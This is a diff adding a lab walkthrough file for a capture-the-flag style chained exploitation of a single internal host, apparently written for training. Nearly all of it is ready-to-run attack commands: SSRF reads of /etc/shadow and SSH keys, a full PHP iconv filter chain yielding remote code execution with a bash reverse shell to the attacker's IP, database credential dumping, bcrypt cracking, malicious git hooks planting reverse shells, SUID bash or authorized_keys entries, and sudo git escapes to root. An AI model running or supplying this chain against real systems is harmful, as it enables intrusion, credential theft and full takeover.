@@ -1,0 +1,380 @@
+================================================================================
+  CHAINED EXPLOITATION LAB — WALKTHROUGH COMMANDS
+  Target: 192.168.71.117
+  Attacker: <YOUR_IP>  (替換成你的攻擊機 IP)
+================================================================================
+
+================================================================================
+PHASE 0 — RECON
+================================================================================
+
+# Full port scan
+nmap -sC -sV -p- 192.168.71.117 -oN full_scan.txt
+
+# Quick scan (if full scan is slow)
+nmap -sC -sV -p 22,80,8080,3306,5432 192.168.71.117
+
+# Web directory enumeration (port 80)
+gobuster dir -u http://192.168.71.117 -w /usr/share/wordlists/dirb/common.txt -x php,html,txt -o gobuster_80.txt
+
+# Check for other web ports (8080, etc.)
+gobuster dir -u http://192.168.71.117:8080 -w /usr/share/wordlists/dirb/common.txt -x php,html,txt -o gobuster_8080.txt
+
+# Grab banner / check headers
+curl -v http://192.168.71.117/
+curl -v http://192.168.71.117:8080/
+
+
+================================================================================
+PHASE 1 — SSRF VIA authURL PARAMETER
+================================================================================
+
+# Identify the vulnerable endpoint (look for authURL parameter)
+# Test basic SSRF — read local files via file://
+curl "http://192.168.71.117/login.php?authURL=file:///etc/passwd"
+
+# SSRF — read internal credentials file
+curl "http://192.168.71.117/login.php?authURL=file:///etc/shadow"
+
+# Try reading SSH keys
+curl "http://192.168.71.117/login.php?authURL=file:///root/.ssh/id_rsa"
+curl "http://192.168.71.117/login.php?authURL=file:///home/"
+
+# Enumerate home directories first
+curl "http://192.168.71.117/login.php?authURL=file:///etc/passwd" | grep "/bin/bash"
+
+# Read SSH private keys per user found
+# (replace <username> with discovered users)
+curl "http://192.168.71.117/login.php?authURL=file:///home/<username>/.ssh/id_rsa"
+
+# Try hitting internal services via SSRF
+curl "http://192.168.71.117/login.php?authURL=http://127.0.0.1:8080/"
+curl "http://192.168.71.117/login.php?authURL=http://localhost:8080/"
+curl "http://192.168.71.117/login.php?authURL=http://127.0.0.1:3000/"
+
+# If you find credential file paths, read them
+curl "http://192.168.71.117/login.php?authURL=file:///var/www/html/config.php"
+curl "http://192.168.71.117/login.php?authURL=file:///var/www/html/.env"
+curl "http://192.168.71.117/login.php?authURL=file:///var/www/html/db.php"
+
+# --- NOTE ---
+# The exact vulnerable endpoint/parameter may differ.
+# Use Burp Suite or browser devtools to identify the authURL parameter.
+# Common patterns:
+#   /login.php?authURL=
+#   /auth?url=
+#   /callback?authURL=
+#   /api/auth?redirect=
+
+
+================================================================================
+PHASE 2 — SSH ACCESS WITH EXTRACTED CREDENTIALS
+================================================================================
+
+# SSH with credentials found from SSRF
+# (replace <username> and <password> with what you found)
+ssh <username>@192.168.71.117
+
+# If you found an SSH key instead:
+chmod 600 id_rsa_found
+ssh -i id_rsa_found <username>@192.168.71.117
+
+# Once logged in, enumerate:
+id
+whoami
+hostname
+cat /etc/passwd
+ls -la /home/
+sudo -l
+
+
+================================================================================
+PHASE 3 — DISCOVER INTERNAL WEB SERVICE + LFI
+================================================================================
+
+# Check for internal services
+ss -tlnp
+netstat -tlnp
+curl http://127.0.0.1:8080/
+curl http://127.0.0.1:80/
+
+# Enumerate internal web service
+curl http://127.0.0.1:8080/ 2>/dev/null | head -50
+
+# Look for LFI in the internal service
+# Common vulnerable parameters: page=, file=, include=, reservation=
+curl "http://127.0.0.1:8080/reserve.php?reservation=/etc/passwd"
+curl "http://127.0.0.1:8080/reserve.php?reservation=../../../etc/passwd"
+
+# Basic PHP filter to read source code (base64-encoded output)
+curl "http://127.0.0.1:8080/reserve.php?reservation=php://filter/convert.base64-encode/resource=reserve.php"
+curl "http://127.0.0.1:8080/reserve.php?reservation=php://filter/convert.base64-encode/resource=config.php"
+curl "http://127.0.0.1:8080/reserve.php?reservation=php://filter/convert.base64-encode/resource=db.php"
+curl "http://127.0.0.1:8080/reserve.php?reservation=php://filter/convert.base64-encode/resource=index.php"
+
+# Decode base64 result
+echo "<base64_output>" | base64 -d
+
+# Advanced PHP filter chain for RCE (the iconv chain from the lab)
+# This uses php://filter/convert.iconv chains to achieve code execution.
+# Replace <YOUR_IP> and port as needed for reverse shell.
+#
+# Set up listener first on attacker machine:
+nc -lvnp 6666
+
+# Then trigger via the filter chain (URL-encode as needed):
+curl "http://127.0.0.1:8080/reserve.php?reservation=php://filter/convert.iconv.UTF8.CSISO2022KR|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP866.CSUNICODE|convert.iconv.CSISOLATIN5.ISO_6937-2|convert.iconv.CP950.UTF-16BE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.865.UTF16|convert.iconv.CP901.ISO6937|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM1161.IBM-932|convert.iconv.MS932.MS936|convert.iconv.BIG5.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.851.UTF-16|convert.iconv.L1.T.618BIT|convert.iconv.ISO-IR-103.850|convert.iconv.PT154.UCS4|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.JS.UNICODE|convert.iconv.L4.UCS2|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.INIS.UTF16|convert.iconv.CSIBM1133.IBM943|convert.iconv.GBK.SJIS|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.PT.UTF32|convert.iconv.KOI8-U.IBM-932|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.DEC.UTF-16|convert.iconv.ISO8859-9.ISO_6937-2|convert.iconv.UTF16.GB13000|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.L6.UNICODE|convert.iconv.CP1282.ISO-IR-90|convert.iconv.CSA_T500-1983.UCS-2BE|convert.iconv.MIK.UCS2|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM1161.IBM-932|convert.iconv.MS932.MS936|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.JS.UNICODE|convert.iconv.L4.UCS2|convert.iconv.UCS-2.OSF00030010|convert.iconv.CSIBM1008.UTF32BE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP861.UTF-16|convert.iconv.L4.GB13000|convert.iconv.BIG5.JOHAB|convert.iconv.CP950.UTF16|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.863.UNICODE|convert.iconv.ISIRI3342.UCS4|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.851.UTF-16|convert.iconv.L1.T.618BIT|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM1161.IBM-932|convert.iconv.MS932.MS936|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.INIS.UTF16|convert.iconv.CSIBM1133.IBM943|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP861.UTF-16|convert.iconv.L4.GB13000|convert.iconv.BIG5.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.UTF8.UTF16LE|convert.iconv.UTF8.CSISO2022KR|convert.iconv.UCS2.UTF8|convert.iconv.8859_3.UCS2|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.PT.UTF32|convert.iconv.KOI8-U.IBM-932|convert.iconv.SJIS.EUCJP-WIN|convert.iconv.L10.UCS4|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP367.UTF-16|convert.iconv.CSIBM901.SHIFT_JISX0213|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.PT.UTF32|convert.iconv.KOI8-U.IBM-932|convert.iconv.SJIS.EUCJP-WIN|convert.iconv.L10.UCS4|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.UTF8.CSISO2022KR|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.863.UTF-16|convert.iconv.ISO6937.UTF16LE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.864.UTF32|convert.iconv.IBM912.NAPLPS|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP861.UTF-16|convert.iconv.L4.GB13000|convert.iconv.BIG5.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.L6.UNICODE|convert.iconv.CP1282.ISO-IR-90|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.INIS.UTF16|convert.iconv.CSIBM1133.IBM943|convert.iconv.GBK.BIG5|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.865.UTF16|convert.iconv.CP901.ISO6937|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP-AR.UTF16|convert.iconv.8859_4.BIG5HKSCS|convert.iconv.MSCP1361.UTF-32LE|convert.iconv.IBM932.UCS-2BE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.L6.UNICODE|convert.iconv.CP1282.ISO-IR-90|convert.iconv.ISO6937.8859_4|convert.iconv.IBM868.UTF-16LE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.L4.UTF32|convert.iconv.CP1250.UCS-2|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM921.NAPLPS|convert.iconv.855.CP936|convert.iconv.IBM-932.UTF-8|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.8859_3.UTF16|convert.iconv.863.SHIFT_JISX0213|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP1046.UTF16|convert.iconv.ISO6937.SHIFT_JISX0213|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP1046.UTF32|convert.iconv.L6.UCS-2|convert.iconv.UTF-16LE.T.61-8BIT|convert.iconv.865.UCS-4LE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.MAC.UTF16|convert.iconv.L8.UTF16BE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CSIBM1161.UNICODE|convert.iconv.ISO-IR-156.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.INIS.UTF16|convert.iconv.CSIBM1133.IBM943|convert.iconv.IBM932.SHIFT_JISX0213|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM1161.IBM-932|convert.iconv.MS932.MS936|convert.iconv.BIG5.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.base64-decode/resource=php://temp&cmd=%2Fbin%2Fbash%20-c%20%22bash%20-i%20%3E%26%20%2Fdev%2Ftcp%2F<YOUR_IP>%2F6666%200%3E%261%22"
+
+
+================================================================================
+PHASE 4 — EXTRACT DATABASE CREDENTIALS FROM CONFIG
+================================================================================
+
+# If you got base64 output from PHP filter, decode it
+echo "<base64_output>" | base64 -d
+
+# Common config file locations to read via LFI:
+# /var/www/html/config.php
+# /var/www/html/includes/config.php
+# /var/www/html/db.php
+# /var/www/html/.env
+# /var/www/internal/config.php
+# /etc/phpmyadmin/config-db.php
+
+# Once you have DB credentials, connect to MySQL
+mysql -u <db_user> -p'<db_password>' -h 127.0.0.1
+
+# Enumerate databases
+SHOW DATABASES;
+USE <database_name>;
+SHOW TABLES;
+
+# Dump user table (look for bcrypt hashes)
+SELECT * FROM users;
+
+# Save hashes to file for cracking
+# (copy the bcrypt hash that looks like: $2b$12$... or $2y$10$...)
+
+
+================================================================================
+PHASE 5 — CRACK BCRYPT HASHES
+================================================================================
+
+# Save hash to file
+echo '$2y$10$<hash_here>' > hash.txt
+
+# Hashcat — bcrypt mode 3200, rule-based attack
+hashcat -m 3200 hash.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule -o cracked.txt
+
+# If hashcat is slow, try John the Ripper
+john --wordlist=/usr/share/wordlists/rockyou.txt --rules=best64 hash.txt
+
+# Check cracked results
+hashcat -m 3200 hash.txt --show
+john --show hash.txt
+
+# --- Alternative wordlists if rockyou doesn't work ---
+hashcat -m 3200 hash.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/d3ad0ne.rule
+hashcat -m 3200 hash.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/dive.rule
+
+
+================================================================================
+PHASE 6 — SSH AS NEW USER (LATERAL MOVEMENT)
+================================================================================
+
+# SSH with cracked credentials
+ssh <new_user>@192.168.71.117
+
+# Enumerate the new user
+id
+whoami
+sudo -l
+ls -la ~/
+find / -user <new_user> -type f 2>/dev/null
+cat ~/.bash_history
+
+
+================================================================================
+PHASE 7 — GIT POST-MERGE HOOK PRIVILEGE ESCALATION
+================================================================================
+
+# Check if there are any Git repos owned by another user
+find / -name ".git" -type d 2>/dev/null
+
+# Look at the git repo
+ls -la /path/to/repo/.git/hooks/
+
+# Check what hooks exist and their permissions
+ls -la /path/to/repo/.git/hooks/post-merge
+cat /path/to/repo/.git/hooks/post-merge
+
+# If you can write to the hooks directory, create a malicious post-merge hook
+# (replace <target_user> with the user you want to escalate to)
+
+# Option A: Reverse shell in post-merge hook
+cat > /path/to/repo/.git/hooks/post-merge << 'EOF'
+#!/bin/bash
+bash -i >& /dev/tcp/<YOUR_IP>/7777 0>&1
+EOF
+chmod +x /path/to/repo/.git/hooks/post-merge
+
+# Option B: Copy bash as SUID
+cat > /path/to/repo/.git/hooks/post-merge << 'EOF'
+#!/bin/bash
+cp /bin/bash /tmp/escalate
+chmod u+s /tmp/escalate
+EOF
+chmod +x /path/to/repo/.git/hooks/post-merge
+
+# Option C: Add your SSH key to target user
+cat > /path/to/repo/.git/hooks/post-merge << 'EOF'
+#!/bin/bash
+echo "ssh-rsa <YOUR_PUBLIC_KEY>" >> /home/<target_user>/.ssh/authorized_keys
+EOF
+chmod +x /path/to/repo/.git/hooks/post-merge
+
+# Trigger the hook — do a git pull/merge in the repo
+cd /path/to/repo
+git pull
+# or create a dummy merge:
+git checkout -b dummy
+git checkout main
+git merge dummy
+
+# Set up listener before triggering (if using reverse shell)
+# On attacker machine:
+nc -lvnp 7777
+
+# If Option B was used:
+/tmp/escalate -p
+
+
+================================================================================
+PHASE 8 — SUDO GIT ABUSE → ROOT
+================================================================================
+
+# Check sudo permissions
+sudo -l
+
+# If you see something like:
+#   (root) NOPASSWD: /usr/bin/git *
+#   (root) /usr/bin/git pull
+#   (root) /usr/bin/git *
+
+# --- Method 1: sudo git -p (pager escape) ---
+# If allowed: sudo git -p <any_command>
+sudo git -p help
+# Then type:  !/bin/bash
+# This drops you into a root shell via the pager
+
+# --- Method 2: sudo git config + hooks ---
+# Set up a repo with a malicious hook
+cd /tmp
+mkdir exploit && cd exploit
+git init
+echo "test" > file.txt
+git add .
+git commit -m "init"
+
+# Create malicious pre-commit hook
+cat > .git/hooks/pre-commit << 'EOF'
+#!/bin/bash
+/bin/bash
+EOF
+chmod +x .git/hooks/pre-commit
+
+# Trigger via sudo
+echo "trigger" > file2.txt
+sudo git add .
+sudo git commit -m "exploit"
+
+# --- Method 3: sudo git pull with post-merge hook ---
+cd /tmp
+mkdir exploit && cd exploit
+git init
+echo "init" > file.txt
+git add . && git commit -m "init"
+git checkout -b other
+echo "change" > file.txt
+git add . && git commit -m "change"
+git checkout master
+
+# Create post-merge hook
+cat > .git/hooks/post-merge << 'EOF'
+#!/bin/bash
+/bin/bash
+EOF
+chmod +x .git/hooks/post-merge
+
+# Trigger merge as root
+sudo git merge other
+
+# --- Method 4: GIT_DIR abuse ---
+# If sudo allows environment variables
+sudo GIT_DIR=/tmp/exploit/.git git pull
+
+# --- Method 5: sudo git log + shell escape ---
+sudo git log
+# Type: !/bin/sh
+
+# --- Method 6: sudo git diff + shell escape ---
+sudo git diff
+# Type: !/bin/sh
+
+# --- Method 7: git apply with patch ---
+cd /tmp
+mkdir exploit && cd exploit
+git init
+
+# Create a patch that writes to /etc/sudoers or /root
+cat > evil.patch << 'EOF'
+--- /dev/null
++++ b/../../../root/.ssh/authorized_keys
+@@ -0,0 +1 @@
++ssh-rsa <YOUR_PUBLIC_KEY> pwned
+EOF
+
+sudo git apply evil.patch
+
+
+================================================================================
+PHASE 9 — CAPTURE FLAGS
+================================================================================
+
+# Once root:
+cat /root/flag.txt
+cat /root/proof.txt
+cat /root/root.txt
+
+# Check for flags in other locations
+find / -name "flag*" -o -name "proof*" -o -name "root.txt" 2>/dev/null
+
+# Grab proof
+whoami
+id
+hostname
+ip addr
+
+
+================================================================================
+NOTES
+================================================================================
+
+# Tool references:
+# - php_filter_chain_generator: https://github.com/synacktiv/php_filter_chain_generator
+#   python3 php_filter_chain_generator.py --chain '<?php system($_GET["cmd"]); ?>'
+#
+# - Useful LFI paths to check:
+#   /etc/passwd, /etc/shadow, /etc/hosts
+#   /proc/self/environ, /proc/self/cmdline
+#   /var/log/apache2/access.log, /var/log/auth.log
+#   /var/www/html/config.php, /var/www/html/.env
+#
+# - Port forwarding (if you need to access internal services from attacker):
+#   ssh -L 8080:127.0.0.1:8080 <user>@192.168.71.117
+#
+# - Stabilize reverse shell:
+#   python3 -c 'import pty; pty.spawn("/bin/bash")'
+#   Ctrl+Z
+#   stty raw -echo; fg
+#   export TERM=xterm
